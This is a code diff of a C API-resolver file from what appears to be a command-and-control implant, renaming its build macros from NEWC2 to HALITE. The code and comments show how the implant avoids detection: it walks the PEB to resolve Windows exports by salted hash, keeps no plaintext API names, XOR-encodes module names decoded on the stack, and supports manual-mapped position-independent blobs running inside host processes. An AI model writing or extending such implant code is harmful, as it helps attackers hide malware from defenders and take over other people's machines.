@@ -12,7 +12,7 @@
  *   loader_peb()      PIC builds: walk PEB->Ldr->InMemoryOrderModuleList,
  *                     match exports by hash against each module's export
  *                     directory - salted ROR13-64, constants regenerated
- *                     per build (NEWC2_HASH_SALT), no strcmp and no
+ *                     per build (HALITE_HASH_SALT), no strcmp and no
  *                     plaintext name surface in the blob. Modules the host
  *                     never loaded (iphlpapi, ...) are pulled in with the
  *                     bootstrap-resolved LoadLibraryA.
@@ -24,7 +24,7 @@
 
 implant_api api;
 
-#ifdef NEWC2_PIC
+#ifdef HALITE_PIC
 /* PIC build: the table carries precomputed hashes only (pic_hash.h). */
 typedef struct {
     uint64_t module;  /* PIC_MOD_*: "<mod>.dll", matched case-insensitively */
@@ -48,27 +48,27 @@ typedef struct {
 #define EA(field, exp, mod) { #mod ".dll", exp,    (void **)&api.field }
 #endif
 
-/* Expand the shared name list into the table. NEWC2_OPTMOD/NEWC2_STR are
+/* Expand the shared name list into the table. HALITE_OPTMOD/HALITE_STR are
  * runtime strings for the generated header, not table rows. */
-#define NEWC2_API(slot)                 E(slot),
-#define NEWC2_API_MOD(slot, mod)        EM(slot, mod),
-#define NEWC2_API_ALIAS(slot, exp, mod) EA(slot, exp, mod),
-#define NEWC2_OPTMOD(str)
-#define NEWC2_STR(str)
+#define HALITE_API(slot)                 E(slot),
+#define HALITE_API_MOD(slot, mod)        EM(slot, mod),
+#define HALITE_API_ALIAS(slot, exp, mod) EA(slot, exp, mod),
+#define HALITE_OPTMOD(str)
+#define HALITE_STR(str)
 
 static const api_entry API_ENTRIES[] = {
 #include "api_names.def"
-    /* Sentinel: the last NEWC2_API_MOD line ends in a comma (the OPTMOD/STR
+    /* Sentinel: the last HALITE_API_MOD line ends in a comma (the OPTMOD/STR
      * hooks expand to nothing), so this absorbs the trailing comma and keeps
      * -Wextra's missing-field-initializers quiet. */
     { 0, 0, NULL }
 };
 
-#undef NEWC2_API
-#undef NEWC2_API_MOD
-#undef NEWC2_API_ALIAS
-#undef NEWC2_OPTMOD
-#undef NEWC2_STR
+#undef HALITE_API
+#undef HALITE_API_MOD
+#undef HALITE_API_ALIAS
+#undef HALITE_OPTMOD
+#undef HALITE_STR
 
 #define API_ENTRY_COUNT (sizeof(API_ENTRIES) / sizeof(API_ENTRIES[0]) - 1)
 
@@ -76,7 +76,7 @@ static const api_entry API_ENTRIES[] = {
 /* loader 1: classic imports (exe builds)                              */
 /* ------------------------------------------------------------------ */
 
-#ifndef NEWC2_PIC
+#ifndef HALITE_PIC
 static int loader_imports(void)
 {
     /* Exe builds link the normal mingw import library, so the resolver may
@@ -96,13 +96,13 @@ static int loader_imports(void)
     }
     return api.Sleep && api.GetTickCount64 && api.LoadLibraryA ? 0 : -1;
 }
-#endif /* !NEWC2_PIC */
+#endif /* !HALITE_PIC */
 
 /* ------------------------------------------------------------------ */
 /* loader 2: PEB walk (PIC builds)                                     */
 /* ------------------------------------------------------------------ */
 
-#ifdef NEWC2_PIC
+#ifdef HALITE_PIC
 
 #define PIC_MAX_MODULES 160
 
@@ -306,7 +306,7 @@ static int loader_peb(void)
 
     /* Pull in modules the host never loaded (a manual-mapped blob may run
      * in a process that never touched iphlpapi/gdi32). The names are
-     * XOR-encoded (api_names.def NEWC2_OPTMOD entries) and decoded onto the
+     * XOR-encoded (api_names.def HALITE_OPTMOD entries) and decoded onto the
      * stack, so the blob carries no plaintext module list either. */
     for (size_t i = 0; i < PIC_OPT_MODULE_COUNT; i++) {
         char mod[PIC_XSTR_MAX_LEN + 1];
@@ -326,11 +326,11 @@ static int loader_peb(void)
     return api.Sleep && api.GetTickCount64 && api.LoadLibraryA ? 0 : -1;
 }
 
-#endif /* NEWC2_PIC */
+#endif /* HALITE_PIC */
 
 int api_init(void)
 {
-#ifdef NEWC2_PIC
+#ifdef HALITE_PIC
     return loader_peb();
 #else
     return loader_imports();
